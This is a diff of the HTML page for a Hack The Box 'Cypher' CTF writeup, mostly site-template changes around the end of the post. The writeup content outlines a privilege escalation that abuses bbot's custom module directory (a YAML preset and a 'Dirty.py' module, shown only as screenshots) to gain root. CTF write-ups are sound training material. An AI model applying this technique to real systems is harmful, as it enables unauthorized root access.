-  - /home/graphasm
-</code></pre>
+<figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">module_dirs:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">/home/graphasm</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>I edited the <code>bbot_preset.yml</code> file.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/97017b8d-dcbb-40ce-8bd5-8c4504aea3fc" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/97017b8d-dcbb-40ce-8bd5-8c4504aea3fc'><img src="https://github.com/user-attachments/assets/97017b8d-dcbb-40ce-8bd5-8c4504aea3fc" alt="image"></p>
 <ul>
 <li><code>Dirty.py created</code>-:</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/edd48d49-d108-49af-971e-051bfe498a2d" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/edd48d49-d108-49af-971e-051bfe498a2d'><img src="https://github.com/user-attachments/assets/edd48d49-d108-49af-971e-051bfe498a2d" alt="image"></p>
 <ul>
 <li>To run a custom preset, use <code>-p</code> and specify the absolute path,<code>-m</code> should hold the module name.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/2f2fd218-119f-4a79-830b-6cdb657fc0fb" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/2f2fd218-119f-4a79-830b-6cdb657fc0fb'><img src="https://github.com/user-attachments/assets/2f2fd218-119f-4a79-830b-6cdb657fc0fb" alt="image"></p>
 <ul>
 <li>Root-:</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/020a7fd5-e6cf-4608-ab35-6fee5a1775bc" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/020a7fd5-e6cf-4608-ab35-6fee5a1775bc'><img src="https://github.com/user-attachments/assets/020a7fd5-e6cf-4608-ab35-6fee5a1775bc" alt="image"></p>
 <hr>
-<h3 id="references">References-:</h3>
+<h3 id="references"><a href="#references" class="headerlink" title="references"></a>References-:</h3>
 <hr>
 <ul>
 <li><a target="_blank" rel="noopener" href="https://hackmd.io/@Chivato/rkAN7Q9NY#Fun-with-Cypher-Injections">Cypher Injection</a></li>
@@ -517,135 +211,4 @@ class dirty(BaseModule):
 <li><a target="_blank" rel="noopener" href="https://www.blacklanternsecurity.com/bbot/Stable/dev/module_howto/">Modules creation for Bbot</a></li>
 </ul>
 <hr>
-
-              
-              <section class="more-writeups" aria-labelledby="more-writeups-title">
-  <div class="mw-head">
-    <h2 id="more-writeups-title">More Writeups</h2>
-    <a class="mw-all" href="/#hack-the-box">All Hack The Box &rarr;</a>
-  </div>
-  <div class="mw-grid">
-<a class="mw-card" href="/posts/ctf/HTB/dog.html" title="dog">
-  <span class="mw-tag">HTB</span>
-  <span class="mw-title">dog</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/HTB/editorial.html" title="editorial">
-  <span class="mw-tag">HTB</span>
-  <span class="mw-title">editorial</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/HTB/greenhorn.html" title="greenhorn">
-  <span class="mw-tag">HTB</span>
-  <span class="mw-title">greenhorn</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/HTB/linkvortex.html" title="linkvortex">
-  <span class="mw-tag">HTB</span>
-  <span class="mw-title">linkvortex</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/HTB/permx.html" title="permx">
-  <span class="mw-tag">HTB</span>
-  <span class="mw-title">permx</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/HTB/planning.html" title="planning">
-  <span class="mw-tag">HTB</span>
-  <span class="mw-title">planning</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-  </div>
-  
-</section>
-              
-              <footer class="site-foot">
-                <span>&copy; 2027 SENSEIXENUS</span>
-                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
-              </footer>
-            </section>
-          </div>
-
-        </div>
-      </main>
-    </div>
-  </div>
-
-  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
-
-  <nav class="taskbar" aria-label="Taskbar">
-    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
-      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
-    </button>
-    <span class="tb-sep" aria-hidden="true"></span>
-    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
-      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
-      <span class="task-label">File Explorer</span>
-    </button>
-
-    <div class="tray">
-      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
-        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
-        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
-      </button>
-      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
-      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
-    </div>
-  </nav>
-
-  <div class="start-menu" id="startMenu" aria-hidden="true">
-    <div class="sm-left">
-      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
-      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
-      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
-      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
-      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
-      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
-      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
-    </div>
-    <div class="sm-right">
-      <div class="sm-user">
-        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
-        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
-      </div>
-      <div class="sm-sep" aria-hidden="true"></div>
-      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
-      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
-      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
-      <div class="sm-shutdown">
-        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
-      </div>
-    </div>
-  </div>
-
-  <div class="modal" id="closeModal" aria-hidden="true">
-    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
-      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
-      <div class="dialog-body">
-        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
-        <div>
-          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
-          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
-        </div>
-      </div>
-      <div class="dialog-actions">
-        <button class="btn" type="button" data-close-modal>Cancel</button>
-        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
-      </div>
-    </div>
-  </div>
-
-  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
-    <div class="shutdown-inner">
-      <div class="spinner" aria-hidden="true"></div>
-      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
-      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
-    </div>
-  </div>
-
-  <div class="toast" id="toast" role="status" aria-live="polite"></div>
-
-  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
-  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
-</body>
-</html>
+<div id="paginator"></div></div><div id="post-footer"><div id="pages"><div class="footer-link" style="width: 50%;text-align:right;border-right:1px #fe2 solid"><a href="/posts/Notes/bash.html">← Next Bash Scripting</a></div><div class="footer-link" style="width: 50%;right:1px;border-left:1px #fe2 solid"><a href="/posts/ctf/HTB/code.html">CTF: HTB Prev →</a></div></div></div></div><div class="bottom-btn"><div><a class="i-top" id="to-top" onClick="scrolls.scrolltop();" title="To Top" style="opacity: 0; display: none;">∧ </a><a class="i-index" id="to-index" onClick="tocControl.change()" title="To Catalog"><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span></a><a class="i-color" id="color-mode" onClick="colorMode.change()" title="Change Theme"></a><a onclick="BgmControl()"><svg id="bgm-control" viewBox="0 0 30 34" fill="currentColor" style="width: 24px; transition: transform .3s;margin-top: 4px"><path d="M25.998 23.422V11.29h3.999v12.132h-3.999zM19.497 6.234h4.001v22.243h-4.001V6.234zM12.998.867h4v32.978h-4V.867zm-6.5 5.367h4.001v22.243H6.498V6.234zm-6.5 5.056h4v12.132h-4V11.29z"></path></svg><audio id="bgm" src="/audio/bgm.mp3" loop crossorigin="anonymous"> </audio></a></div></div></article><aside><div id="about"><a href="/" id="logo"><img src="/images/avatar.jpg" alt="root💀senseicat:~#" style="margin:0;border-radius:8px;"></a><h1 id="Dr"><a href="/">SENSEIXENUS</a></h1><div id="description"><p>Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.</p></div><div id="social-links"><a class="social" target="_blank" rel="noopener" href="https://github.com/SENSEiXENUS"><i class="fab fa-github" alt="GitHub"></i></a><a class="social" target="_blank" rel="noopener" href="https://twitter.com/sense1xenus"><i class="fab fa-twitter" alt="X"></i></a><a class="social" href="/atom.xml"><i class="fa fa-rss" alt="RSS"></i></a></div></div><div id="aside-block"><div id="toc-div"><h1>Catalog</h1><ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#ctf-hackthebox"><span class="toc-number">1.</span> <span class="toc-text">CTF: HACKTHEBOX</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#lab-cypher"><span class="toc-number">2.</span> <span class="toc-text">LAB-: CYPHER</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#data-exfiltration-from-neo4j-db-with-ssrf-rabbit-hole"><span class="toc-number">3.</span> <span class="toc-text">Data exfiltration from neo4j db with SSRF [Rabbit hole]</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#arbitrary-code-execution-in-bbot"><span class="toc-number">4.</span> <span class="toc-text">Arbitrary Code Execution in  bbot</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#references"><span class="toc-number">5.</span> <span class="toc-text">References-:</span></a></li></ol></div></div><footer><nobr>Published with <a target="_blank" rel="noopener" href="http://hexo.io">Hexo</a></nobr><wbr><nobr> Theme <a target="_blank" rel="noopener" href="https://github.com/Yue-plus/hexo-theme-arknights">Arknights</a></nobr><wbr><nobr> by <a target="_blank" rel="noopener" href="https://github.com/Yue-plus">Yue_plus</a></nobr></footer></aside></main><canvas id="canvas-dust"></canvas><script defer src="/js/slide.js"></script></body></html>
